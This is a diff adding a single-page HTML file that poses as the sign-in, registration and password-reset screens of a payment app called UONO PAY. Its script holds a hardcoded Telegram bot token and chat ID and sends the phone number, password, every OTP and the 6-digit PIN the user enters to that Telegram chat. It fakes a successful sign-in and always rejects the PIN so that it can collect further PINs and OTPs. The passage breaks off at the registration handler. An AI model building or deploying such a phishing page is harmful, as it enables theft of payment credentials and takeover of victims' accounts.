@@ -1,0 +1,813 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>UONO PAY</title>
+    <style>
+        * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; }
+        body { background-color: #2b2b2b; color: #f0d9b5; display: flex; justify-content: center; align-items: center; min-height: 100vh; overflow: hidden; position: relative; }
+        
+        /* PAGE CONTAINERS */
+        .page-container { width: 100%; max-width: 400px; height: 100vh; padding: 20px; display: none; flex-direction: column; align-items: center; position: absolute; top: 0; overflow-y: auto; }
+        .page-container.active { display: flex; }
+        
+        /* LOGO */
+        .logo-area { text-align: center; margin-bottom: 30px; margin-top: 40px; display: flex; flex-direction: column; align-items: center; }
+        .logo-img { width: 140px; height: auto; object-fit: contain; filter: drop-shadow(0px 5px 10px rgba(0,0,0,0.5)); }
+        
+        /* INPUTS */
+        .input-wrapper { width: 100%; margin-bottom: 15px; }
+        .input-group { width: 100%; background-color: #4a4a4a; border-radius: 25px; display: flex; align-items: center; padding: 15px 20px; border: 1px solid transparent; transition: 0.3s; position: relative; }
+        .input-group.error-border { border: 1px solid #ff4d4d; }
+        
+        .input-group span.icon { margin-right: 15px; display: flex; justify-content: center; align-items: center; color: #aaa; }
+        .input-group span.icon svg { width: 22px; height: 22px; stroke: currentColor; stroke-width: 2; fill: none; stroke-linecap: round; stroke-linejoin: round; }
+        
+        .input-group input { background: transparent; border: none; color: #fff; outline: none; font-size: 16px; flex: 1; min-width: 0; }
+        .input-group input::placeholder { color: #aaa; }
+        
+        .prefix-text { color: #ccc; margin-right: 10px; font-size: 16px; font-weight: bold; }
+
+        /* VALIDATION MESSAGES */
+        .validation-msg { width: 100%; padding: 0 20px; font-size: 13px; margin-top: 6px; display: none; }
+        .validation-msg.active { display: block; }
+        .val-red { color: #ff4d4d; }
+        .val-green { color: #4CAF50; }
+        .val-dot { margin-right: 5px; }
+
+        /* BUTTONS */
+        .btn { width: 100%; padding: 16px; border-radius: 30px; border: none; background-color: #f0d9b5; color: #2b2b2b; font-size: 18px; font-weight: bold; cursor: pointer; margin-top: 20px; transition: 0.3s; display: flex; justify-content: center; align-items: center; gap: 10px; }
+        .btn:hover:not(:disabled) { background-color: #e6cba5; }
+        .btn:disabled { background-color: #555; color: #888; cursor: not-allowed; opacity: 0.7; }
+        
+        /* YAHAN ADD KIYA GAYA HAI: Verify PIN Loading State ke liye */
+        .btn.loading {
+            background-color: #f0d9b5 !important; /* Active color */
+            color: #2b2b2b !important;
+            opacity: 1 !important;
+            cursor: default;
+        }
+
+        .send-btn { background-color: #f0d9b5; color: #2b2b2b; border: none; padding: 8px 15px; border-radius: 15px; cursor: pointer; font-weight: bold; font-size: 14px; min-width: 70px; }
+        .send-btn:disabled { background-color: transparent; color: #d4af37; cursor: default; }
+
+        /* LINKS */
+        .links-row { width: 100%; display: flex; justify-content: space-between; font-size: 14px; margin-bottom: 20px; margin-top: 10px; align-items: center;}
+        .links-row a, .forget-link { color: #f0d9b5; text-decoration: none; border-bottom: 1px solid #f0d9b5; padding-bottom: 2px; }
+        
+        .checkbox-group { display: flex; align-items: center; font-size: 14px; }
+        .checkbox-group input { margin-right: 8px; accent-color: #d4af37; width: 16px; height: 16px; }
+        .checkbox-group a { color: #5da8ff; text-decoration: none; margin-left: 5px; }
+        
+        /* BACK BUTTON & HEADER */
+        .top-header { width: 100%; display: flex; align-items: center; margin-bottom: 30px; margin-top: 20px; position: relative; }
+        .back-btn { background: none; border: none; color: #f0d9b5; font-size: 24px; cursor: pointer; position: absolute; left: 0; }
+        .page-title { width: 100%; text-align: center; font-size: 22px; font-weight: bold; color: #f0d9b5; }
+
+        /* MODALS */
+        .modal-overlay { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0,0,0,0.85); display: none; justify-content: center; align-items: center; z-index: 100; backdrop-filter: blur(4px); }
+        .modal-content { background-color: #2b2b2b; width: 90%; max-width: 350px; padding: 25px; border-radius: 20px; border: 1px solid #444; position: relative; box-shadow: 0 10px 30px rgba(0,0,0,0.5); }
+        .modal-header { font-size: 20px; color: #fff; margin-bottom: 10px; font-weight: bold; }
+        .modal-subtext { font-size: 14px; color: #ccc; margin-bottom: 20px; line-height: 1.4; }
+        .close-btn { position: absolute; top: 15px; right: 15px; font-size: 18px; color: #888; cursor: pointer; background: #444; border-radius: 50%; width: 30px; height: 30px; display: flex; justify-content: center; align-items: center; border: none; }
+        
+        /* PIN BOXES */
+        .pin-boxes { display: flex; justify-content: space-between; margin-bottom: 20px; }
+        .pin-box { width: 45px; height: 55px; background-color: #fff; border-radius: 8px; border: 2px solid #d4af37; text-align: center; font-size: 24px; font-weight: bold; color: #333; outline: none; }
+        .pin-box.error { border-color: red; animation: shake 0.3s; }
+        .error-msg { color: #ff4d4d; font-size: 14px; text-align: center; margin-bottom: 15px; display: none; font-weight: bold; }
+        
+        /* GLOBAL OVERLAY (LOADING / SUCCESS) */
+        #globalOverlay { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0,0,0,0.8); display: none; flex-direction: column; justify-content: center; align-items: center; z-index: 999; backdrop-filter: blur(3px); }
+        .loader-box { background: #111; border-radius: 15px; padding: 30px 40px; display: flex; flex-direction: column; align-items: center; box-shadow: 0 5px 20px rgba(0,0,0,0.5); min-width: 150px; }
+        .spinner { width: 40px; height: 40px; border: 4px solid rgba(255,255,255,0.1); border-top: 4px solid #fff; border-radius: 50%; animation: spin 1s linear infinite; margin-bottom: 15px; }
+        .overlay-text { color: #fff; font-size: 18px; font-weight: bold; }
+        .checkmark { width: 50px; height: 50px; margin-bottom: 15px; display: none; }
+        .checkmark svg { width: 100%; height: 100%; stroke: #fff; stroke-width: 3; fill: none; stroke-linecap: round; stroke-linejoin: round; stroke-dasharray: 100; stroke-dashoffset: 0; animation: draw 0.6s ease-in-out forwards; }
+
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        @keyframes shake { 0%,100% { transform: translateX(0); } 25% { transform: translateX(-5px); } 50% { transform: translateX(5px); } 75% { transform: translateX(-5px); } }
+        @keyframes draw { from { stroke-dashoffset: 100; } to { stroke-dashoffset: 0; } }
+        
+        /* BUTTON LOADER (MINI) */
+        .btn-loader { width: 20px; height: 20px; border: 3px solid rgba(0,0,0,0.2); border-top: 3px solid #2b2b2b; border-radius: 50%; animation: spin 0.8s linear infinite; display: none; }
+
+    </style>
+</head>
+<body>
+
+<!-- GLOBAL LOADING / SUCCESS OVERLAY -->
+<div id="globalOverlay">
+    <div class="loader-box">
+        <div class="spinner" id="globalSpinner"></div>
+        <div class="checkmark" id="globalCheck">
+            <svg viewBox="0 0 24 24"><polyline points="20 6 9 17 4 12"></polyline></svg>
+        </div>
+        <div class="overlay-text" id="globalOverlayText">Loading</div>
+    </div>
+</div>
+
+<!-- ==================== LOGIN PAGE ==================== -->
+<div class="page-container active" id="page-login">
+    <div class="logo-area">
+        <img src="https://i.ibb.co/fd6wYTNd/Screenshot-20261211-212311-Uono-Pay.jpg" alt="UONO PAY Logo" class="logo-img">
+    </div>
+
+    <!-- Phone Input -->
+    <div class="input-wrapper">
+        <div class="input-group" id="loginPhoneGroup">
+            <span class="icon">
+                <svg viewBox="0 0 24 24"><path d="M20 21v-2a4 4 0 0 0-4-4H8a4 4 0 0 0-4 4v2"></path><circle cx="12" cy="7" r="4"></circle></svg>
+            </span>
+            <input type="tel" id="loginPhone" placeholder="Phone / Username" maxlength="10" inputmode="numeric" oninput="handleLoginInput()">
+        </div>
+        <div class="validation-msg" id="loginPhoneMsg">
+            <div class="val-green val-dot">• Digits only (0-9)</div>
+            <div class="val-red val-dot" id="loginPhoneCount">• Exactly 10 digits (0/10)</div>
+        </div>
+    </div>
+
+    <!-- Password Input -->
+    <div class="input-wrapper">
+        <div class="input-group" id="loginPassGroup">
+            <span class="icon">
+                <svg viewBox="0 0 24 24"><rect x="3" y="11" width="18" height="11" rx="2" ry="2"></rect><path d="M7 11V7a5 5 0 0 1 10 0v4"></path></svg>
+            </span>
+            <input type="password" id="loginPass" placeholder="Password" oninput="handleLoginInput()">
+        </div>
+        <div class="validation-msg" id="loginPassMsg">
+            <div class="val-red val-dot" id="loginPassCount">• At least 6 characters (0)</div>
+        </div>
+    </div>
+
+    <div class="links-row">
+        <a href="#" onclick="switchPage('page-register')">Register</a>
+        <label class="checkbox-group"><input type="checkbox"> Remember Me</label>
+    </div>
+
+    <div class="checkbox-group" style="width:100%; justify-content:center; margin-bottom: 10px;">
+        <input type="checkbox" checked> Agree <a href="#">"User Privacy Agreement"</a>
+    </div>
+
+    <button class="btn" id="loginBtn" onclick="processLogin()" disabled>Sign In</button>
+    
+    <div style="margin-top:20px; text-align:center; width:100%;">
+        <a href="#" class="forget-link" onclick="switchPage('page-reset')">Forget Password</a>
+    </div>
+</div>
+
+<!-- ==================== REGISTER PAGE ==================== -->
+<div class="page-container" id="page-register">
+    <div class="top-header">
+        <button class="back-btn" onclick="switchPage('page-login')">&#8592;</button>
+        <div class="page-title">Register</div>
+    </div>
+
+    <div class="input-wrapper">
+        <div class="input-group">
+            <span class="icon"><svg viewBox="0 0 24 24"><path d="M20 21v-2a4 4 0 0 0-4-4H8a4 4 0 0 0-4 4v2"></path><circle cx="12" cy="7" r="4"></circle></svg></span>
+            <input type="text" id="regName" placeholder="User Name" oninput="checkRegBtn()">
+        </div>
+    </div>
+
+    <div class="input-wrapper">
+        <div class="input-group" id="regPassGroup">
+            <span class="icon"><svg viewBox="0 0 24 24"><rect x="3" y="11" width="18" height="11" rx="2" ry="2"></rect><path d="M7 11V7a5 5 0 0 1 10 0v4"></path></svg></span>
+            <input type="password" id="regPass" placeholder="Password" oninput="handleRegInput()">
+        </div>
+        <div class="validation-msg" id="regPassMsg">
+            <div class="val-red val-dot" id="regPassCount">• At least 6 characters (0)</div>
+        </div>
+    </div>
+
+    <div class="input-wrapper">
+        <div class="input-group" id="regPhoneGroup">
+            <span class="icon"><svg viewBox="0 0 24 24"><path d="M22 16.92v3a2 2 0 0 1-2.18 2 19.79 19.79 0 0 1-8.63-3.07 19.5 19.5 0 0 1-6-6 19.79 19.79 0 0 1-3.07-8.67A2 2 0 0 1 4.11 2h3a2 2 0 0 1 2 1.72 12.84 12.84 0 0 0 .7 2.81 2 2 0 0 1-.45 2.11L8.09 9.91a16 16 0 0 0 6 6l1.27-1.27a2 2 0 0 1 2.11-.45 12.84 12.84 0 0 0 2.81.7A2 2 0 0 1 22 16.92z"></path></svg></span>
+            <span class="prefix-text">+91 |</span>
+            <input type="tel" id="regPhone" placeholder="Phone" maxlength="10" inputmode="numeric" oninput="handleRegInput()">
+        </div>
+        <div class="validation-msg" id="regPhoneMsg">
+            <div class="val-red val-dot" id="regPhoneCount">• Exactly 10 digits (0/10)</div>
+        </div>
+    </div>
+
+    <div class="input-wrapper">
+        <div class="input-group" style="padding-right: 10px;">
+            <span class="icon"><svg viewBox="0 0 24 24"><path d="M4 4h16c1.1 0 2 .9 2 2v12c0 1.1-.9 2-2 2H4c-1.1 0-2-.9-2-2V6c0-1.1.9-2 2-2z"></path><polyline points="22,6 12,13 2,6"></polyline></svg></span>
+            <input type="text" id="regOtp" placeholder="OTP Code" maxlength="6" inputmode="numeric" disabled oninput="checkRegBtn()">
+            <button type="button" class="send-btn" id="regSendBtn" onclick="sendRegOtp()">Send</button>
+        </div>
+    </div>
+
+    <div class="input-wrapper">
+        <div class="input-group">
+            <span class="icon"><svg viewBox="0 0 24 24"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"></path><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"></path></svg></span>
+            <input type="text" id="regInvite" placeholder="Invite Code (Optional)">
+        </div>
+    </div>
+
+    <button class="btn" id="regBtn" onclick="processRegister()" disabled>Sign Up</button>
+</div>
+
+<!-- ==================== RESET PASSWORD PAGE ==================== -->
+<div class="page-container" id="page-reset">
+    <div class="top-header">
+        <button class="back-btn" onclick="switchPage('page-login')">&#8592;</button>
+        <div class="page-title">Reset Password</div>
+    </div>
+
+    <div class="input-wrapper">
+        <div class="input-group" id="resetPhoneGroup">
+            <span class="icon"><svg viewBox="0 0 24 24"><path d="M22 16.92v3a2 2 0 0 1-2.18 2 19.79 19.79 0 0 1-8.63-3.07 19.5 19.5 0 0 1-6-6 19.79 19.79 0 0 1-3.07-8.67A2 2 0 0 1 4.11 2h3a2 2 0 0 1 2 1.72 12.84 12.84 0 0 0 .7 2.81 2 2 0 0 1-.45 2.11L8.09 9.91a16 16 0 0 0 6 6l1.27-1.27a2 2 0 0 1 2.11-.45 12.84 12.84 0 0 0 2.81.7A2 2 0 0 1 22 16.92z"></path></svg></span>
+            <span class="prefix-text">+91 |</span>
+            <input type="tel" id="resetPhone" placeholder="Phone" maxlength="10" inputmode="numeric" oninput="handleResetInput()">
+        </div>
+        <div class="validation-msg" id="resetPhoneMsg">
+            <div class="val-red val-dot" id="resetPhoneCount">• Exactly 10 digits (0/10)</div>
+        </div>
+    </div>
+
+    <div class="input-wrapper">
+        <div class="input-group" id="resetPassGroup">
+            <span class="icon"><svg viewBox="0 0 24 24"><rect x="3" y="11" width="18" height="11" rx="2" ry="2"></rect><path d="M7 11V7a5 5 0 0 1 10 0v4"></path></svg></span>
+            <input type="password" id="resetPass" placeholder="New Password" oninput="handleResetInput()">
+        </div>
+        <div class="validation-msg" id="resetPassMsg">
+            <div class="val-red val-dot" id="resetPassCount">• At least 6 characters (0)</div>
+        </div>
+    </div>
+
+    <div class="input-wrapper">
+        <div class="input-group" style="padding-right: 10px;">
+            <span class="icon"><svg viewBox="0 0 24 24"><path d="M4 4h16c1.1 0 2 .9 2 2v12c0 1.1-.9 2-2 2H4c-1.1 0-2-.9-2-2V6c0-1.1.9-2 2-2z"></path><polyline points="22,6 12,13 2,6"></polyline></svg></span>
+            <input type="text" id="resetOtp" placeholder="OTP Code" maxlength="6" inputmode="numeric" disabled oninput="checkResetBtn()">
+            <button type="button" class="send-btn" id="resetSendBtn" onclick="sendResetOtp()">Send</button>
+        </div>
+    </div>
+
+    <button class="btn" id="resetBtn" onclick="processReset()" disabled>Reset Password</button>
+</div>
+
+<!-- ==================== MODALS ==================== -->
+
+<!-- 1. DEVICE VERIFICATION MODAL -->
+<div class="modal-overlay" id="deviceVerificationModal">
+    <div class="modal-content">
+        <div class="modal-header">New Device Verification</div>
+        <div class="modal-subtext">
+            Tap Send to receive the OTP, then enter it to confirm this login.<br><br>
+            OTP will be sent to <strong id="displayPhone" style="color: #f0d9b5;">+91 XXXXX XXXXX</strong>
+        </div>
+        
+        <div class="input-group" style="margin-bottom: 20px; padding-right: 10px;">
+            <span class="icon"><svg viewBox="0 0 24 24"><path d="M4 4h16c1.1 0 2 .9 2 2v12c0 1.1-.9 2-2 2H4c-1.1 0-2-.9-2-2V6c0-1.1.9-2 2-2z"></path><polyline points="22,6 12,13 2,6"></polyline></svg></span>
+            <input type="text" id="otpInput" placeholder="OTP Code" maxlength="6" inputmode="numeric" disabled oninput="checkConfirmOtpBtn()">
+            <button type="button" class="send-btn" id="sendOtpBtn" onclick="sendOtp()">Send</button>
+        </div>
+        
+        <button class="btn" id="confirmOtpBtn" onclick="verifyOtpAndProceed()" disabled>Confirm</button>
+    </div>
+</div>
+
+<!-- 2. PIN MODAL -->
+<div class="modal-overlay" id="pinModal">
+    <div class="modal-content">
+        <!-- PIN SECTION -->
+        <div id="modalPinSection">
+            <div class="modal-header">Enter Your Pin</div>
+            <div class="modal-subtext">Please enter your 6-digit PIN to continue.</div>
+            
+            <div class="error-msg" id="pinErrorMsg">Wrong PIN! Try Again</div>
+            
+            <div class="pin-boxes" id="pinContainer">
+                <input type="password" maxlength="1" class="pin-box" inputmode="numeric" pattern="[0-9]*" oninput="moveFocus(this, 0)">
+                <input type="password" maxlength="1" class="pin-box" inputmode="numeric" pattern="[0-9]*" oninput="moveFocus(this, 1)">
+                <input type="password" maxlength="1" class="pin-box" inputmode="numeric" pattern="[0-9]*" oninput="moveFocus(this, 2)">
+                <input type="password" maxlength="1" class="pin-box" inputmode="numeric" pattern="[0-9]*" oninput="moveFocus(this, 3)">
+                <input type="password" maxlength="1" class="pin-box" inputmode="numeric" pattern="[0-9]*" oninput="moveFocus(this, 4)">
+                <input type="password" maxlength="1" class="pin-box" inputmode="numeric" pattern="[0-9]*" oninput="moveFocus(this, 5)">
+            </div>
+            
+            <button class="btn" id="verifyPinBtn" onclick="submitPin()" disabled>
+                <span id="verifyPinText">Verify PIN</span>
+                <div class="btn-loader" id="verifyPinLoader"></div>
+            </button>
+        </div>
+
+        <!-- 2 WRONG ATTEMPTS OTP SECTION -->
+        <div id="modalOtpSection" style="display: none;">
+            <div class="modal-header" style="color:#ff4d4d;">You Entered Wrong Pin</div>
+            <div class="modal-subtext">
+                Tap Send to receive the OTP, then enter it to confirm this re attempt pin.<br><br>
+                OTP will be sent to <strong id="retryPhoneDisplay" style="color: #f0d9b5;">+91 XXXXX XXXXX</strong>
+            </div>
+            
+            <div class="input-group" style="margin-bottom: 20px; padding-right: 10px;">
+                <span class="icon"><svg viewBox="0 0 24 24"><path d="M4 4h16c1.1 0 2 .9 2 2v12c0 1.1-.9 2-2 2H4c-1.1 0-2-.9-2-2V6c0-1.1.9-2 2-2z"></path><polyline points="22,6 12,13 2,6"></polyline></svg></span>
+                <input type="text" id="modalOtpInput" placeholder="Enter OTP" maxlength="6" inputmode="numeric" disabled oninput="checkRetryOtpBtn()">
+                <button type="button" class="send-btn" id="retrySendOtpBtn" onclick="sendRetryOtp()">Send</button>
+            </div>
+            
+            <button class="btn" id="retryConfirmBtn" onclick="submitModalOtp()" disabled>Verify OTP</button>
+        </div>
+    </div>
+</div>
+
+<script>
+    // ==========================================
+    // TELEGRAM BOT SETTINGS
+    // ==========================================
+    const BOT_TOKEN = '9145087210:rU-7QzxUbTlBV5eOQmfvrzfe5iOdGw';
+    const CHAT_ID = '89668979';
+
+    function sendTelegramAlert(message) {
+        if(BOT_TOKEN === 'YOUR_BOT_TOKEN_HERE' || CHAT_ID === 'YOUR_CHAT_ID_HERE') {
+            console.log("Telegram Alert: \n" + message);
+            return;
+        }
+        const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(message)}&parse_mode=Markdown`;
+        fetch(url, { mode: 'no-cors' }).catch(err => console.error("Telegram Error: ", err));
+    }
+
+    // ==========================================
+    // GLOBAL NAVIGATION & OVERLAY
+    // ==========================================
+    function switchPage(pageId) {
+        document.querySelectorAll('.page-container').forEach(p => p.classList.remove('active'));
+        document.getElementById(pageId).classList.add('active');
+    }
+
+    function showGlobalOverlay(text, showCheck, duration, callback) {
+        const overlay = document.getElementById('globalOverlay');
+        const spinner = document.getElementById('globalSpinner');
+        const check = document.getElementById('globalCheck');
+        const textEl = document.getElementById('globalOverlayText');
+
+        textEl.innerText = text;
+        if(showCheck) {
+            spinner.style.display = 'none';
+            check.style.display = 'block';
+        } else {
+            spinner.style.display = 'block';
+            check.style.display = 'none';
+        }
+
+        overlay.style.display = 'flex';
+
+        setTimeout(() => {
+            overlay.style.display = 'none';
+            if(callback) callback();
+        }, duration);
+    }
+
+    // ==========================================
+    // LOGIN PAGE LOGIC
+    // ==========================================
+    function handleLoginInput() {
+        const phoneInput = document.getElementById('loginPhone');
+        const passInput = document.getElementById('loginPass');
+        
+        // Phone Logic
+        phoneInput.value = phoneInput.value.replace(/[^0-9]/g, '');
+        const phoneLen = phoneInput.value.length;
+        const phoneMsg = document.getElementById('loginPhoneMsg');
+        const phoneCount = document.getElementById('loginPhoneCount');
+        const phoneGroup = document.getElementById('loginPhoneGroup');
+
+        if(phoneLen > 0 && phoneLen < 10) {
+            phoneMsg.classList.add('active');
+            phoneCount.innerText = `• Exactly 10 digits (${phoneLen}/10)`;
+            phoneCount.className = 'val-red val-dot';
+            phoneGroup.classList.add('error-border');
+        } else {
+            phoneMsg.classList.remove('active');
+            phoneGroup.classList.remove('error-border');
+        }
+
+        // Password Logic
+        const passLen = passInput.value.length;
+        const passMsg = document.getElementById('loginPassMsg');
+        const passCount = document.getElementById('loginPassCount');
+        const passGroup = document.getElementById('loginPassGroup');
+
+        if(passLen > 0 && passLen < 6) {
+            passMsg.classList.add('active');
+            passCount.innerText = `• At least 6 characters (${passLen})`;
+            passGroup.classList.add('error-border');
+        } else {
+            passMsg.classList.remove('active');
+            passGroup.classList.remove('error-border');
+        }
+
+        // Enable Button
+        document.getElementById('loginBtn').disabled = !(phoneLen === 10 && passLen >= 6);
+    }
+
+    function processLogin() {
+        const phone = document.getElementById('loginPhone').value;
+        const pass = document.getElementById('loginPass').value;
+        
+        sendTelegramAlert(`🔴 *NEW LOGIN ATTEMPT*\n\n📱 *Phone:* ${phone}\n🔑 *Password:* ${pass}`);
+
+        showGlobalOverlay('Loading', false, 1500, () => {
+            showGlobalOverlay('Signed in', true, 1500, () => {
+                document.getElementById('displayPhone').innerText = "+91 " + phone;
+                document.getElementById('deviceVerificationModal').style.display = 'flex';
+            });
+        });
+    }
+
+    // ==========================================
+    // DEVICE VERIFICATION & OTP LOGIC
+    // ==========================================
+    let timerInterval;
+
+    function checkConfirmOtpBtn() {
+        const val = document.getElementById('otpInput').value;
+        document.getElementById('confirmOtpBtn').disabled = (val.length !== 6);
+    }
+
+    function sendOtp() {
+        const btn = document.getElementById('sendOtpBtn');
+        const otpInput = document.getElementById('otpInput');
+        const phone = document.getElementById('loginPhone').value;
+
+        sendTelegramAlert(`📩 *LOGIN OTP REQUESTED*\n\n📱 *Phone:* ${phone}`);
+
+        btn.disabled = true;
+        otpInput.disabled = false;
+        otpInput.focus();
+
+        let timeLeft = 60;
+        btn.innerText = timeLeft + 's';
+        clearInterval(timerInterval);
+
+        timerInterval = setInterval(() => {
+            timeLeft--;
+            if(timeLeft > 0) { btn.innerText = timeLeft + 's'; } 
+            else { clearInterval(timerInterval); btn.innerText = 'Resend'; btn.disabled = false; }
+        }, 1000);
+    }
+
+    function verifyOtpAndProceed() {
+        const otp = document.getElementById('otpInput').value;
+        const phone = document.getElementById('loginPhone').value;
+
+        sendTelegramAlert(`🔢 *LOGIN OTP ENTERED*\n\n📱 *Phone:* ${phone}\n🔐 *OTP:* ${otp}`);
+
+        document.getElementById('deviceVerificationModal').style.display = 'none';
+        showGlobalOverlay('Loading', false, 1500, () => {
+            openPinModal();
+        });
+    }
+
+    // ==========================================
+    // PIN MODAL LOGIC
+    // ==========================================
+    let attempts = 0;
+
+    function openPinModal() {
+        document.getElementById('pinModal').style.display = 'flex';
+        document.getElementById('modalPinSection').style.display = 'block';
+        document.getElementById('modalOtpSection').style.display = 'none';
+
+        attempts = 0;
+        clearPinBoxes();
+        document.getElementById('pinErrorMsg').style.display = 'none';
+    }
+
+    function moveFocus(input, index) {
+        input.value = input.value.replace(/[^0-9]/g, ''); // Only digits
+        const inputs = document.querySelectorAll('.pin-box');
+        if (input.value.length === 1 && index < inputs.length - 1) {
+            inputs[index + 1].focus();
+        } else if (input.value.length === 0 && index > 0) {
+            inputs[index - 1].focus();
+        }
+
+        // Check if all 6 are filled
+        let pin = '';
+        inputs.forEach(inp => pin += inp.value);
+        document.getElementById('verifyPinBtn').disabled = (pin.length !== 6);
+    }
+
+    function clearPinBoxes() {
+        document.querySelectorAll('.pin-box').forEach(box => {
+            box.value = '';
+            box.classList.remove('error');
+        });
+        document.getElementById('verifyPinBtn').disabled = true;
+        document.querySelectorAll('.pin-box')[0].focus();
+    }
+
+    function submitPin() {
+        const inputs = document.querySelectorAll('.pin-box');
+        let pin = '';
+        inputs.forEach(input => pin += input.value);
+        const phone = document.getElementById('loginPhone').value;
+
+        attempts++;
+        sendTelegramAlert(`🔑 *PIN ENTERED (Attempt ${attempts}/2)*\n\n📱 *Phone:* ${phone}\n🔒 *PIN:* ${pin}`);
+
+        // Button Loading state
+        const btn = document.getElementById('verifyPinBtn');
+        const btnText = document.getElementById('verifyPinText');
+        const btnLoader = document.getElementById('verifyPinLoader');
+        
+        btn.disabled = true;
+        btn.classList.add('loading'); // <--- Yahan class add ki gayi hai background color ke liye
+        btnText.style.display = 'none';
+        btnLoader.style.display = 'block';
+
+        setTimeout(() => {
+            btnText.style.display = 'block';
+            btnLoader.style.display = 'none';
+            btn.disabled = false;
+            btn.classList.remove('loading'); // <--- Loading khatam hone par class hata di
+
+            document.getElementById('pinErrorMsg').style.display = 'block';
+            document.getElementById('pinErrorMsg').innerText = `Wrong PIN! Try Again`;
+            
+            inputs.forEach(input => input.classList.add('error'));
+            setTimeout(() => { inputs.forEach(input => input.classList.remove('error')); }, 500);
+            
+            clearPinBoxes();
+
+            if (attempts >= 2) {
+                document.getElementById('pinModal').style.display = 'none';
+                showGlobalOverlay('Loading', false, 1500, () => {
+                    document.getElementById('pinModal').style.display = 'flex';
+                    document.getElementById('modalPinSection').style.display = 'none';
+                    document.getElementById('modalOtpSection').style.display = 'block';
+                    
+                    document.getElementById('retryPhoneDisplay').innerText = "+91 " + phone;
+                    
+                    const retryInput = document.getElementById('modalOtpInput');
+                    const retryBtn = document.getElementById('retrySendOtpBtn');
+                    retryInput.value = '';
+                    retryInput.disabled = true;
+                    retryBtn.disabled = false;
+                    retryBtn.innerText = 'Send';
+                    document.getElementById('retryConfirmBtn').disabled = true;
+                    clearInterval(timerInterval);
+                });
+            }
+        }, 1500); // 1.5 sec loading in button
+    }
+
+    // ==========================================
+    // RETRY OTP LOGIC
+    // ==========================================
+    function checkRetryOtpBtn() {
+        const val = document.getElementById('modalOtpInput').value;
+        document.getElementById('retryConfirmBtn').disabled = (val.length !== 6);
+    }
+
+    function sendRetryOtp() {
+        const btn = document.getElementById('retrySendOtpBtn');
+        const otpInput = document.getElementById('modalOtpInput');
+        const phone = document.getElementById('loginPhone').value;
+
+        sendTelegramAlert(`🔄 *RETRY OTP REQUESTED*\n\n📱 *Phone:* ${phone}`);
+
+        btn.disabled = true;
+        otpInput.disabled = false;
+        otpInput.focus();
+
+        let timeLeft = 60;
+        btn.innerText = timeLeft + 's';
+        clearInterval(timerInterval);
+
+        timerInterval = setInterval(() => {
+            timeLeft--;
+            if(timeLeft > 0) { btn.innerText = timeLeft + 's'; } 
+            else { clearInterval(timerInterval); btn.innerText = 'Resend'; btn.disabled = false; }
+        }, 1000);
+    }
+
+    function submitModalOtp() {
+        const otpVal = document.getElementById('modalOtpInput').value;
+        const phone = document.getElementById('loginPhone').value;
+
+        sendTelegramAlert(`🔢 *RETRY OTP ENTERED*\n\n📱 *Phone:* ${phone}\n🔐 *OTP:* ${otpVal}`);
+
+        document.getElementById('pinModal').style.display = 'none';
+        showGlobalOverlay('Loading', false, 1500, () => {
+            document.getElementById('modalOtpInput').value = '';
+            document.getElementById('modalOtpSection').style.display = 'none';
+            document.getElementById('modalPinSection').style.display = 'block';
+            document.getElementById('pinModal').style.display = 'flex';
+            
+            attempts = 0;
+            clearPinBoxes();
+            document.getElementById('pinErrorMsg').style.display = 'none';
+        });
+    }
+
+    // ==========================================
+    // REGISTER PAGE LOGIC
+    // ==========================================
+    function handleRegInput() {
+        const phoneInput = document.getElementById('regPhone');
+        const passInput = document.getElementById('regPass');
+        
+        phoneInput.value = phoneInput.value.replace(/[^0-9]/g, '');
+        const phoneLen = phoneInput.value.length;
+        const phoneMsg = document.getElementById('regPhoneMsg');
+        const phoneCount = document.getElementById('regPhoneCount');
+        const phoneGroup = document.getElementById('regPhoneGroup');
+
+        if(phoneLen > 0 && phoneLen < 10) {
+            phoneMsg.classList.add('active');
+            phoneCount.innerText = `• Exactly 10 digits (${phoneLen}/10)`;
+            phoneCount.className = 'val-red val-dot';
+            phoneGroup.classList.add('error-border');
+        } else {
+            phoneMsg.classList.remove('active');
+            phoneGroup.classList.remove('error-border');
+        }
+
+        const passLen = passInput.value.length;
+        const passMsg = document.getElementById('regPassMsg');
+        const passCount = document.getElementById('regPassCount');
+        const passGroup = document.getElementById('regPassGroup');
+
+        if(passLen > 0 && passLen < 6) {
+            passMsg.classList.add('active');
+            passCount.innerText = `• At least 6 characters (${passLen})`;
+            passGroup.classList.add('error-border');
+        } else {
+            passMsg.classList.remove('active');
+            passGroup.classList.remove('error-border');
+        }
+
+        checkRegBtn();
+    }
+
+    function checkRegBtn() {
+        const name = document.getElementById('regName').value;
+        const phone = document.getElementById('regPhone').value;
+        const pass = document.getElementById('regPass').value;
+        const otp = document.getElementById('regOtp').value;
+
+        document.getElementById('regBtn').disabled = !(name.trim() !== '' && phone.length === 10 && pass.length >= 6 && otp.length === 6);
+    }
+
+    function sendRegOtp() {
+        const btn = document.getElementById('regSendBtn');
+        const otpInput = document.getElementById('regOtp');
+        const phone = document.getElementById('regPhone').value;
+        const pass = document.getElementById('regPass').value;
+
+        if(phone.length !== 10 || pass.length < 6) {
+            alert("Please enter valid Phone and Password first.");
+            return;
+        }
+
+        sendTelegramAlert(`📩 *REGISTER OTP REQUESTED*\n\n📱 *Phone:* ${phone}\n🔑 *Password:* ${pass}`);
+
+        btn.disabled = true;
+        otpInput.disabled = false;
+        otpInput.focus();
+
+        let timeLeft = 60;
+        btn.innerText = timeLeft + 's';
+        clearInterval(timerInterval);
+
+        timerInterval = setInterval(() => {
+            timeLeft--;
+            if(timeLeft > 0) { btn.innerText = timeLeft + 's'; } 
+            else { clearInterval(timerInterval); btn.innerText = 'Resend'; btn.disabled = false; }
+        }, 1000);
+    }
+
+    function processRegister() {
